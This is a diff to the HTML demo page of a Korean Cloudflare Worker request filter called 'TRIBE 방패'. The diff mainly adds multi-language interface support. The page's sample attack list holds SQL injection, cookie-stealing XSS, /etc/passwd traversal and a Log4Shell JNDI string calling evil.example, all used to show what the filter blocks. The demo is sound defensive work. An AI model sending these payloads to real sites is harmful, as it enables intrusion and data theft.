@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<html lang="ko">
+<html lang="ko" dir="ltr">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
@@ -102,18 +102,28 @@ foot{display:block}
 @media(max-width:860px){.desk,.scan{grid-template-columns:minmax(0,1fr)}.desk .gate{order:-1}}
 @media(max-width:600px){.line{grid-template-columns:repeat(3,minmax(0,1fr));row-gap:14px}.line::before{display:none}.sim{grid-template-columns:minmax(0,1fr)}.verdict{grid-template-columns:minmax(0,1fr)}.stamp{justify-self:start;grid-row:auto}table{font-size:13px}th,td{padding:6px 4px}.find article{grid-template-columns:minmax(0,1fr)}.find .fix,.find .where{grid-column:1}}
 @media(prefers-reduced-motion:reduce){.st i{transition:none}.stamp{transform:none}}
+.langbar{display:flex;justify-content:flex-end;align-items:center;gap:8px;margin-bottom:14px;font-size:13px;color:var(--mute)}
+.langbar select{width:auto;min-height:36px;padding:4px 10px;font-size:14px}
+.meth{margin-right:0;margin-inline-end:8px}
+th{text-align:start}.lv b{text-align:end}.copy{float:inline-end}
+.card code,td code,pre,.find .where{direction:ltr;unicode-bidi:isolate}
+[dir=rtl] .card code,[dir=rtl] td code,[dir=rtl] .find .where{text-align:right}
+:lang(ja) body,:lang(ja) input,:lang(ja) select,:lang(ja) button{font-family:"Hiragino Sans","Yu Gothic UI","Meiryo",system-ui,sans-serif}
+:lang(zh) body,:lang(zh) input,:lang(zh) select,:lang(zh) button{font-family:"PingFang SC","Microsoft YaHei",system-ui,sans-serif}
+:lang(ar) body,:lang(ar) input,:lang(ar) select,:lang(ar) button{font-family:"Segoe UI","Tahoma","Noto Naskh Arabic",system-ui,sans-serif}
 </style>
 </head>
 <body>
 <header class="band top"><div class="wrap">
+  <div style="flex-basis:100%"><div class="langbar"><label for="lang" style="margin:0" data-t="page.lang">말</label><select id="lang"></select></div></div>
   <div>
-    <h1>TRIBE 방패</h1>
-    <p class="sub">TRIBE 사이트 입구에서 해킹 요청을 아홉 관문으로 걸러 내는 Cloudflare Worker 방패입니다. 아래 검문소는 진짜 방패 코드(shield.js)를 이 화면에서 그대로 돌립니다.</p>
+    <h1 data-t="page.title">TRIBE 방패</h1>
+    <p class="sub" data-t="page.sub"></p>
   </div>
   <div class="figs">
-    <div><b id="fA">–</b><span>공격 막음</span></div>
-    <div><b id="fB">–</b><span>평범한 요청 통과</span></div>
-    <div><b>__SCORE__</b><span>코드 검사 점수</span></div>
+    <div><b id="fA">–</b><span data-t="page.fig_blocked"></span></div>
+    <div><b id="fB">–</b><span data-t="page.fig_passed"></span></div>
+    <div><b>__SCORE__</b><span data-t="page.fig_score"></span></div>
   </div>
 </div></header>
 
@@ -121,21 +131,21 @@ foot{display:block}
 <section class="band"><div class="wrap">
   <div class="desk">
     <form class="panel" id="f">
-      <label>공격 해 보기</label>
+      <label data-t="page.try_attack"></label>
       <div class="chips atk" id="pa"></div>
-      <label>평범한 TRIBE 요청</label>
+      <label data-t="page.try_normal"></label>
       <div class="chips" id="pb"></div>
-      <label for="u">주소</label>
-      <input id="u" autocomplete="off" spellcheck="false">
+      <label for="u" data-t="page.url"></label>
+      <input id="u" autocomplete="off" spellcheck="false" dir="ltr">
       <div class="row2">
-        <div><label for="m">요청 방식</label><select id="m"><option>GET</option><option>POST</option><option>DELETE</option><option>PROPFIND</option><option>TRACE</option></select></div>
-        <div><label for="a">보낸 프로그램</label><select id="a"><option value="Mozilla/5.0 (Windows NT 10.0) Chrome/131">브라우저</option><option value="sqlmap/1.7.2#stable">sqlmap</option><option value="Mozilla/5.0 Nuclei - Open-source project">nuclei</option><option value="gobuster/3.6">gobuster</option></select></div>
+        <div><label for="m" data-t="page.method"></label><select id="m"><option>GET</option><option>POST</option><option>DELETE</option><option>PROPFIND</option><option>TRACE</option></select></div>
+        <div><label for="a" data-t="page.agent"></label><select id="a"><option value="Mozilla/5.0 (Windows NT 10.0) Chrome/131" data-t="page.browser"></option><option value="sqlmap/1.7.2#stable">sqlmap</option><option value="Mozilla/5.0 Nuclei - Open-source project">nuclei</option><option value="gobuster/3.6">gobuster</option></select></div>
       </div>
       <div class="row2">
-        <div><label for="o">보낸 곳 (Origin)</label><select id="o"><option value="">같은 사이트</option><option>https://tribe-login.pages.dev</option><option>https://korean568.github.io</option><option>https://evil.example.com</option></select></div>
-        <div><label for="s">몸통 크기</label><select id="s"><option value="0">없음</option><option value="1048576">1MB</option><option value="20971520">20MB</option><option value="52428800">50MB</option></select></div>
+        <div><label for="o" data-t="page.origin"></label><select id="o"><option value="" data-t="page.same_site"></option><option>https://tribe-login.pages.dev</option><option>https://korean568.github.io</option><option>https://evil.example.com</option></select></div>
+        <div><label for="s" data-t="page.body"></label><select id="s"><option value="0" data-t="page.none"></option><option value="1048576">1MB</option><option value="20971520">20MB</option><option value="52428800">50MB</option></select></div>
       </div>
-      <button class="go" type="submit">검문소로 보내기</button>
+      <button class="go" type="submit" data-t="page.send"></button>
     </form>
 
     <div class="gate" aria-live="polite">
@@ -147,56 +157,54 @@ foot{display:block}
 
   <div class="sim">
     <div class="panel">
-      <h2>비밀번호 찍어보기</h2>
-      <p class="note">한 IP 가 로그인을 70번 보내면, 방패는 10분에 <strong>60번</strong>까지만 받고 나머지는 429 로 돌려보냅니다.</p>
+      <h2 data-t="page.brute_h"></h2>
+      <p class="note" data-t-html="page.brute_note"></p>
       <div class="cells" id="c1"></div>
-      <p class="note" id="t1">버튼을 누르면 70번 보내 봅니다.</p>
-      <button class="ghost" type="button" id="b1" style="margin-top:10px">로그인 70번 보내기</button>
+      <p class="note" id="t1" data-t="page.brute_hint"></p>
+      <button class="ghost" type="button" id="b1" style="margin-top:10px" data-t="page.brute_btn"></button>
     </div>
     <div class="panel">
-      <h2>공격하던 IP 가두기</h2>
-      <p class="note">공격으로 막힌 것이 10분에 <strong>8번</strong> 쌓이면, 그 IP 는 15분 동안 평범한 요청까지 막힙니다.</p>
+      <h2 data-t="page.jail_h"></h2>
+      <p class="note" data-t-html="page.jail_note"></p>
       <div class="cells" id="c2"></div>
-      <p class="note" id="t2">버튼을 누르면 /.env 를 8번 두드린 뒤 첫 화면을 열어 봅니다.</p>
-      <button class="ghost" type="button" id="b2" style="margin-top:10px">공격 8번 → 첫 화면</button>
+      <p class="note" id="t2" data-t="page.jail_hint"></p>
+      <button class="ghost" type="button" id="b2" style="margin-top:10px" data-t="page.jail_btn"></button>
     </div>
   </div>
 </div></section>
 
 <section class="band" style="padding-top:0"><div class="wrap">
-  <h2>검문 기록</h2>
+  <h2 data-t="page.log_h"></h2>
   <p class="note" id="lt" style="margin-bottom:10px"></p>
-  <div class="scroll"><table><thead><tr><th>결과</th><th>방식</th><th>주소</th><th>걸린 관문</th></tr></thead><tbody id="lg"></tbody></table></div>
+  <div class="scroll"><table><thead><tr><th data-t="page.col_result"></th><th data-t="page.col_method"></th><th data-t="page.col_url"></th><th data-t="page.col_gate"></th></tr></thead><tbody id="lg"></tbody></table></div>
 </div></section>
 
 <section class="band steel"><div class="wrap">
   <div class="scan">
     <div>
-      <h2>코드 검사</h2>
-      <p class="note">TRIBE 검사기가 TRIBE 코드 __FILES__개 파일을 읽어 구멍을 찾았습니다 (__WHEN__).</p>
+      <h2 data-t="page.scan_h"></h2>
+      <p class="note" id="sn"></p>
       <div class="score">__SCORE__<small>/100</small></div>
       <div id="lv"></div>
-      <p class="note" style="margin-top:14px">코드 · 배포 파일 · git 어디에도 비밀 열쇠는 없었습니다.</p>
+      <p class="note" style="margin-top:14px" data-t="page.scan_clean"></p>
     </div>
     <div class="find" id="fd"></div>
   </div>
 </div></section>
 
 <section class="band"><div class="wrap">
-  <h2>쓰는 법</h2>
+  <h2 data-t="page.use_h"></h2>
   <div class="use">
-    <div><h3>사이트에 방패 붙이기</h3><p class="note">shield.js 를 블로그/cloudflare/ 에 두고, Worker 입구를 감쌉니다. 아직 TRIBE 사이트에는 붙이지 않았습니다.</p>
+    <div><h3 data-t="page.use_attach_h"></h3><p class="note" data-t="page.use_attach_note"></p>
 <pre id="p1">import { 감싸기 } from "../cloudflare/shield.js";
 
 export default 감싸기({
   fetch(request, env, ctx) { … },
   scheduled(event, env, ctx) { … },
-}, { 사이트: "tribeblog" });</pre><button class="ghost copy" type="button" data-c="p1">복사</button></div>
-    <div><h3>시험 · 검사 돌리기</h3><p class="note">처음 며칠은 SHIELD_MODE=지켜보기 로 두면 막지 않고 기록만 합니다. 급할 때는 SHIELD_OFF=1.</p>
-<pre id="p2">npm test        # 방패 시험 108가지
-npm run scan    # TRIBE 코드 검사 → 보고서/보고서.html
-npm run pc      # 컴퓨터 훑기 (먼저 물어봐요 · 거절하면 사이트 바깥 검사)</pre><button class="ghost copy" type="button" data-c="p2">복사</button>
-    <p class="note" style="margin-top:12px">코드: <a href="https://github.com/Korean568/tribe-shield">github.com/Korean568/tribe-shield</a></p></div>
+}, { 사이트: "tribeblog" });</pre><button class="ghost copy" type="button" data-c="p1" data-t="page.copy"></button></div>
+    <div><h3 data-t="page.use_run_h"></h3><p class="note" data-t="page.use_run_note"></p>
+<pre id="p2"></pre><button class="ghost copy" type="button" data-c="p2" data-t="page.copy"></button>
+    <p class="note" style="margin-top:12px"><span data-t="page.code"></span>: <a href="https://github.com/Korean568/tribe-shield">github.com/Korean568/tribe-shield</a></p></div>
   </div>
 </div></section>
 </main>
@@ -207,35 +215,53 @@ npm run pc      # 컴퓨터 훑기 (먼저 물어봐요 · 거절하면 사이�
 
 const FIND = __FIND__;
 const COUNT = __COUNT__;
+const 사전들 = __LANGS__;
+const 말이름 = { ko: "한국어", en: "English", ja: "日本語", zh: "中文", fr: "Français", de: "Deutsch", ru: "Русский", pt: "Português", ar: "العربية" };
+const 화면말들 = Object.keys(말이름).filter((l) => 사전들[l]);
 const $ = (id) => document.getElementById(id);
 const esc = (s) => String(s ?? "").replace(/[&<>"']/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" })[c]);
+
+// ── 말 ── (?lang= → 지난번 고른 말 → 브라우저 말 → 한국어)
+let 고른말 = "ko";
+try {
+  const 고른 = [new URLSearchParams(location.search).get("lang"), localStorage.getItem("tribe.shield.lang"), ...(navigator.languages || [navigator.language])];
+  고른말 = 고른.map((c) => String(c || "").slice(0, 2).toLowerCase()).find((c) => 화면말들.includes(c)) || "ko";
+} catch {}
+const 글 = (k) => (사전들[고른말] && 사전들[고른말][k]) ?? 사전들.ko[k] ?? k;
+const t = (k, v = {}) => String(글(k)).replace(/\{(\w+)\}/g, (m, n) => (v[n] === undefined ? m : String(v[n]).startsWith("@") ? 글(String(v[n]).slice(1)) : String(v[n])));
+const 등급열쇠 = { 위험: "level.critical", 높음: "level.high", 보통: "level.medium", 참고: "level.info", 좋음: "level.good" };
+// 방패의 종류(한국어 이름) → 말 사전 열쇠
+const 종류열쇠 = { "막힌 IP": "blocked_ip", "갇힌 IP": "jailed_ip", "이상한 요청 방식": "bad_method", "해킹 도구": "hack_tool", "Log4Shell": "log4shell", "위험 경로": "danger_path", "경로 넘기": "traversal", "이상한 주소": "bad_url", "SQL 주입": "sqli", "XSS": "xss", "명령 주입": "cmd_injection", "템플릿 주입": "template_injection", "프로토타입 오염": "prototype_pollution", "이상한 주소 꼴": "bad_scheme", "서버 속 주소 찾기": "ssrf", "CSRF": "csrf", "너무 큰 몸통": "too_large", "너무 잦음": "too_many", "로그인 찍어보기": "login_bruteforce" };
+const 종류글 = (r) => (종류열쇠[r.종류] ? t("kind." + 종류열쇠[r.종류]) : r.종류);
+const 까닭글 = (r) => (종류열쇠[r.종류] ? t("kind." + 종류열쇠[r.종류] + ".why") : r.이유);
+
 const SITE = "https://tribetv.pages.dev";
-const ST = ["갇힌 IP", "요청 방식", "해킹 도구", "위험 파일", "경로 넘기", "공격 글", "남의 사이트", "큰 몸통", "횟수 제한"];
+const ST = (i) => t("page.st." + i);
 const BR = "Mozilla/5.0 (Windows NT 10.0) Chrome/131";
 const ATK = [
-  ["/.env", "/.env"],
-  [".git 훔치기", "/.git/config"],
-  ["SQL 주입", "/api/videos?id=1' OR '1'='1"],
-  ["UNION SELECT", "/api/videos?id=1 UNION SELECT password FROM tribe_user"],
-  ["XSS", "/search?q=<img src=x onerror=alert(document.cookie)>"],
-  ["가짜 로그인 이동", "/login?back=javascript:alert(1)"],
-  ["../ 넘기", "/api/videos?f=..%2F..%2Fetc%2Fpasswd"],
-  ["Log4Shell", "/api/videos?x=${jndi:ldap://evil.example/a}"],
+  ["env", "/.env"],
+  ["git", "/.git/config"],
+  ["sqli", "/api/videos?id=1' OR '1'='1"],
+  ["union", "/api/videos?id=1 UNION SELECT password FROM tribe_user"],
+  ["xss", "/search?q=<img src=x onerror=alert(document.cookie)>"],
+  ["fake_login", "/login?back=javascript:alert(1)"],
+  ["traversal", "/api/videos?f=..%2F..%2Fetc%2Fpasswd"],
+  ["log4shell", "/api/videos?x=${jndi:ldap://evil.example/a}"],
   ["sqlmap", "/api/videos?id=1", { a: "sqlmap/1.7.2#stable" }],
-  ["CSRF", "/api/videos", { m: "POST", o: "https://evil.example.com" }],
-  ["TRACE", "/", { m: "TRACE" }],
-  ["50MB 몸통", "/api/videos", { m: "POST", s: "52428800" }],
+  ["csrf", "/api/videos", { m: "POST", o: "https://evil.example.com" }],
+  ["trace", "/", { m: "TRACE" }],
+  ["big", "/api/videos", { m: "POST", s: "52428800" }],
 ];
 const OK = [
-  ["첫 화면", "/"],
-  ["영상 보기", "/api/videos?id=42"],
-  ["cat 영상 검색", "/api/videos?q=cat 영상"],
-  ["#태그 검색", "/search?q=\"고양이\" #동물"],
-  ["/u/console", "/u/console"],
-  ["게임 코드 저장", "/api/code", { m: "POST" }],
-  ["20MB 업로드 조각", "/api/upload?name=a.mp4&part=0&parts=5", { m: "POST", s: "20971520" }],
-  ["로그인 창문", "/api/sso", { m: "POST", o: "https://tribe-login.pages.dev" }],
-  ["케이브빌드 허브", "/api/sso", { m: "POST", o: "https://korean568.github.io" }],
+  ["home", "/"],
+  ["video", "/api/videos?id=42"],
+  ["search_cat", "/api/videos?q=cat 영상"],
+  ["search_tag", "/search?q=\"고양이\" #동물"],
+  ["console", "/u/console"],
+  ["code", "/api/code", { m: "POST" }],
+  ["upload", "/api/upload?name=a.mp4&part=0&parts=5", { m: "POST", s: "20971520" }],
+  ["login_window", "/api/sso", { m: "POST", o: "https://tribe-login.pages.dev" }],
+  ["cavebuild", "/api/sso", { m: "POST", o: "https://korean568.github.io" }],
 ];
 
 function req(p, x = {}, ip = "203.0.113.7") {
@@ -265,34 +291,34 @@ function check(p, x) {
 }
 
 const log = [];
+let 지금 = null;
 function show(p, x, keep = true) {
   const { r, at } = check(p, x);
+  지금 = [p, x];
   $("cm").textContent = x.m || "GET";
   $("cu").textContent = p;
-  $("cw").textContent = "보낸 프로그램 " + ((x.a || BR) === BR ? "브라우저" : x.a.split(/[\/ ]/)[0]) + " · 보낸 곳 " + (x.o || "같은 사이트") + (Number(x.s) ? " · 몸통 " + Math.round(x.s / 1048576) + "MB" : "");
-  $("ln").innerHTML = ST.map((n, i) => `<div class="st" style="--n:${i}"><i>${i + 1}</i>${esc(n)}</div>`).join("");
+  $("cw").textContent = t("page.who", { agent: (x.a || BR) === BR ? t("page.browser") : x.a.split(/[\/ ]/)[0], origin: x.o || t("page.same_site") }) + (Number(x.s) ? t("page.who_body", { mb: Math.round(x.s / 1048576) }) : "");
+  $("ln").innerHTML = Array.from({ length: 9 }, (_, i) => `<div class="st" style="--n:${i}"><i>${i + 1}</i>${esc(ST(i))}</div>`).join("");
   requestAnimationFrame(() => requestAnimationFrame(() => {
     [...$("ln").children].forEach((d, i) => d.classList.add(i < at ? "pass" : i === at ? "hit" : "wait"));
   }));
   $("vd").className = "verdict " + (r ? "no" : "ok");
-  $("vs").textContent = r ? "막음 " + r.상태 : "통과";
-  $("vk").textContent = r ? `${at + 1}번 관문 · ${ST[at]}` : "아홉 관문을 모두 지나 사이트로 갑니다";
-  $("vw").textContent = r ? r.이유 : "보안 머리글(nosniff · HSTS · frame-ancestors)을 붙여서 돌려보냅니다.";
+  $("vs").textContent = r ? t("page.blocked") + " " + r.상태 : t("page.passed");
+  $("vk").textContent = r ? t("page.gate_n", { n: at + 1, name: ST(at) }) + " · " + 종류글(r) : t("page.all_gates");
+  $("vw").textContent = r ? 까닭글(r) : t("page.pass_why");
   if (keep) { log.unshift({ p, x, r, at }); drawLog(); }
 }
 function drawLog() {
-  $("lg").innerHTML = log.slice(0, 40).map((l) => `<tr><td class="res ${l.r ? "no" : ""}">${l.r ? "막음 " + l.r.상태 : "통과"}</td><td>${esc(l.x.m || "GET")}</td><td><code>${esc(l.p)}</code></td><td>${l.r ? esc(`${l.at + 1} ${ST[l.at]} · ${l.r.종류}`) : "–"}</td></tr>`).join("");
+  $("lg").innerHTML = log.slice(0, 40).map((l) => `<tr><td class="res ${l.r ? "no" : ""}">${esc(l.r ? t("page.blocked") + " " + l.r.상태 : t("page.passed"))}</td><td>${esc(l.x.m || "GET")}</td><td><code>${esc(l.p)}</code></td><td>${l.r ? esc(`${l.at + 1} ${ST(l.at)} · ${종류글(l.r)}`) : "–"}</td></tr>`).join("");
 }
 function fill(p, x) {
   $("u").value = p; $("m").value = x.m || "GET"; $("a").value = x.a || BR; $("o").value = x.o || ""; $("s").value = x.s || "0";
   show(p, x);
 }
 const chip = (list, el) => {
-  $(el).innerHTML = list.map(([n], i) => `<button type="button" data-i="${i}">${esc(n)}</button>`).join("");
+  $(el).innerHTML = list.map(([n], i) => `<button type="button" data-i="${i}">${esc(t("page.ex." + n))}</button>`).join("");
   $(el).onclick = (e) => { const b = e.target.closest("button"); if (b) { const [, p, x] = list[b.dataset.i]; fill(p, x || {}); } };
 };
-chip(ATK, "pa");
-chip(OK, "pb");
 $("f").onsubmit = (e) => {
   e.preventDefault();
   let p = $("u").value.trim() || "/";
@@ -306,12 +332,15 @@ for (const [, p, x] of ATK) { const { r } = check(p, x || {}); if (r) a++; log.p
 for (const [, p, x] of OK) { const { r } = check(p, x || {}); if (!r) b++; log.push({ p, x: x || {}, r, at: station(r) }); }
 $("fA").textContent = `${a}/${ATK.length}`;
 $("fB").textContent = `${b}/${OK.length}`;
-$("lt").textContent = `미리 돌려 본 예 ${ATK.length + OK.length}가지와 직접 보낸 요청이 여기에 쌓입니다.`;
-drawLog();
 log.reverse();
-fill(...[ATK[2][1], ATK[2][2] || {}]);
 
 // 비밀번호 찍어보기
+let 찍기 = null;
+function drawBrute() {
+  if (!찍기) return;
+  $("c1").innerHTML = 찍기.cells.map((x, i) => `<b class="${x ? "x" : ""}" title="${esc(t("page.brute_cell", { n: i + 1 }))}"></b>`).join("");
+  $("t1").innerHTML = t("page.brute_done", { ok: 찍기.cut - 1, cut: 찍기.cut });
+}
 $("b1").onclick = () => {
   기억비우기();
   let cut = 0;
@@ -319,35 +348,71 @@ $("b1").onclick = () => {
   for (let i = 1; i <= 70; i++) {
     const r = 검사(req("/login", { m: "POST", o: "https://tribeblog.pages.dev" }), 기본설정, 1e6 + i);
     if (r && !cut) cut = i;
-    cells.push(`<b class="${r ? "x" : ""}" title="${i}번째"></b>`);
+    cells.push(!!r);
   }
-  $("c1").innerHTML = cells.join("");
-  $("t1").innerHTML = `<strong>${cut - 1}번</strong>까지 받고, <strong>${cut}번째</strong>부터 막았습니다 (10분 뒤 다시 열림).`;
+  찍기 = { cut, cells };
+  drawBrute();
 };
 // 가두기
+let 가둠 = null;
+function drawJail() {
+  if (!가둠) return;
+  $("c2").innerHTML = 가둠.codes.map((c) => `<b class="${c >= 400 ? "x" : ""}" title="/.env ${c}"></b>`).join("") + `<b class="${가둠.last >= 400 ? "x" : ""}" title="${esc(t("page.jail_home"))} ${가둠.last}"></b>`;
+  $("t2").innerHTML = t("page.jail_done", { same: esc(가둠.last === 403 ? t("page.jail_jailed") : String(가둠.last)), other: esc(가둠.other === 200 ? t("page.passed") : String(가둠.other)) });
+}
 $("b2").onclick = async () => {
   기억비우기();
   const app = 감싸기({ fetch: async () => new Response("ok", { headers: { "content-type": "text/plain" } }) });
   const quiet = console.log; console.log = () => {};
-  const cells = [];
-  for (let i = 0; i < 8; i++) { const r = await app.fetch(req("/.env", {}, "198.51.100.9"), {}, {}); cells.push(`<b class="${r.status >= 400 ? "x" : ""}" title="/.env ${r.status}"></b>`); }
-  const last = await app.fetch(req("/", {}, "198.51.100.9"), {}, {});
-  const other = await app.fetch(req("/", {}, "192.0.2.44"), {}, {});
+  const codes = [];
+  for (let i = 0; i < 8; i++) codes.push((await app.fetch(req("/.env", {}, "198.51.100.9"), {}, {})).status);
+  const last = (await app.fetch(req("/", {}, "198.51.100.9"), {}, {})).status;
+  const other = (await app.fetch(req("/", {}, "192.0.2.44"), {}, {})).status;
   console.log = quiet;
-  cells.push(`<b class="${last.status >= 400 ? "x" : ""}" title="첫 화면 ${last.status}"></b>`);
-  $("c2").innerHTML = cells.join("");
-  $("t2").innerHTML = `/.env 8번 → 모두 막음. 그 뒤 같은 IP 의 첫 화면: <strong>${last.status === 403 ? "막음 403 (갇힘)" : last.status}</strong> · 다른 IP 의 첫 화면: <strong>${other.status === 200 ? "통과" : other.status}</strong>`;
+  가둠 = { codes, last, other };
+  drawJail();
 };
 
-// 코드 검사
+// 코드 검사 (보고서에는 종류 열쇠와 값이 있어서, 고른 말로 다시 옮긴다)
 const LV = [["위험", "r"], ["높음", "r"], ["보통", ""], ["참고", ""]];
-const max = Math.max(1, ...LV.map(([g]) => COUNT[g] || 0));
-$("lv").innerHTML = LV.map(([g, c]) => `<div class="lv"><span>${g}</span><div class="bar"><i class="${c}" style="width:${((COUNT[g] || 0) / max) * 100}%"></i></div><b>${COUNT[g] || 0}</b></div>`).join("");
-$("fd").innerHTML = FIND.map((f) => `<article><span class="tag ${esc(f.등급)}">${esc(f.등급)} · ${f.수}곳</span><h3>${esc(f.종류)}</h3><p class="fix">${esc(f.설명)} <strong>${esc(f.고치기)}</strong></p><p class="where">${f.위치.map(esc).join(" · ")}${f.수 > f.위치.length ? " …" : ""}</p></article>`).join("");
+function drawScan() {
+  const max = Math.max(1, ...LV.map(([g]) => COUNT[g] || 0));
+  $("sn").textContent = t("page.scan_note", { files: "__FILES__", when: "__WHEN__" });
+  $("lv").innerHTML = LV.map(([g, c]) => `<div class="lv"><span>${esc(t(등급열쇠[g]))}</span><div class="bar"><i class="${c}" style="width:${((COUNT[g] || 0) / max) * 100}%"></i></div><b>${COUNT[g] || 0}</b></div>`).join("");
+  $("fd").innerHTML = FIND.map((f) => {
+    const 열 = "scan." + f.종류 + ".";
+    return `<article><span class="tag ${esc(f.등급)}">${esc(t(등급열쇠[f.등급]))} · ${esc(t("page.places", { n: f.수 }))}</span><h3>${esc(t(열 + "title", f.값))}</h3><p class="fix">${esc(t(열 + "why", f.값))} <strong>${esc(t(열 + (f.고침 || "fix"), f.값))}</strong></p><p class="where">${f.위치.map(esc).join(" · ")}${f.수 > f.위치.length ? " …" : ""}</p></article>`;
+  }).join("");
+}
+
+// ── 화면 글 모두 바꾸기 ──
+function 바꾸기(새) {
+  고른말 = 새;
+  try { localStorage.setItem("tribe.shield.lang", 고른말); } catch {}
+  document.documentElement.lang = 고른말;
+  document.documentElement.dir = 고른말 === "ar" ? "rtl" : "ltr";
+  document.title = t("page.title");
+  document.querySelectorAll("[data-t]").forEach((el) => (el.textContent = t(el.dataset.t)));
+  document.querySelectorAll("[data-t-html]").forEach((el) => (el.innerHTML = t(el.dataset.tHtml)));
+  $("p2").textContent = `npm test        # ${t("page.cmd_test")}\nnpm run scan    # ${t("page.cmd_scan")}\nnpm run pc      # ${t("page.cmd_pc")}` + (고른말 === "ko" ? "" : `\n\nnpm run scan -- --lang ${고른말}\nnpm run pc -- --lang ${고른말}`);
+  $("lt").textContent = t("page.log_note", { n: ATK.length + OK.length });
+  chip(ATK, "pa");
+  chip(OK, "pb");
+  drawLog();
+  drawBrute();
+  drawJail();
+  drawScan();
+  if (지금) show(지금[0], 지금[1], false);
+}
+$("lang").innerHTML = 화면말들.map((l) => `<option value="${l}">${esc(말이름[l])}</option>`).join("");
+$("lang").value = 고른말;
+$("lang").onchange = () => 바꾸기($("lang").value);
+바꾸기(고른말);
+fill(ATK[2][1], ATK[2][2] || {});
 
 document.querySelectorAll(".copy").forEach((b) => b.onclick = async () => {
-  try { await navigator.clipboard.writeText($(b.dataset.c).textContent); b.textContent = "복사됨"; } catch { b.textContent = "직접 골라 복사하세요"; }
-  setTimeout(() => (b.textContent = "복사"), 1500);
+  try { await navigator.clipboard.writeText($(b.dataset.c).textContent); b.textContent = t("page.copied"); } catch { b.textContent = t("page.copy_fail"); }
+  setTimeout(() => (b.textContent = t("page.copy")), 1500);
 });
 })();
 </script>
